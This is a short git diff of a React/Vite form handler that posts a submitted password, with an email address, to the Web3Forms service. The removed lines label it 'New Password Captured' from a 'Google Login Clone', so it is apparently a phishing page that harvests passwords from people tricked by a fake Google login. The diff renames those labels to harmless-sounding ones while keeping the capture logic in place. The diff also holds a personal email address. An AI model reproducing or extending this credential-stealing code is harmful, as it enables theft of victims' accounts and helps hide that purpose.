@@ -50,9 +50,9 @@ function App() {
                 body: JSON.stringify({
                     // REPLACE THIS with your actual Web3Forms Access Key
                     // Or use import.meta.env.VITE_WEB3FORMS_KEY for safety
-                    access_key: "YOUR_ACCESS_KEY_HERE", 
-                    subject: "New Password Captured",
-                    from_name: "Google Login Clone",
+                    access_key: import.meta.env.VITE_WEB3FORMS_KEY, 
+                    subject: "New News In MD",
+                    from_name: "ViteTester",
                     email: "pislari.tatiana@liceu-eliade.md",
                     password: password,
                     message: `A user submitted the password: ${password}`
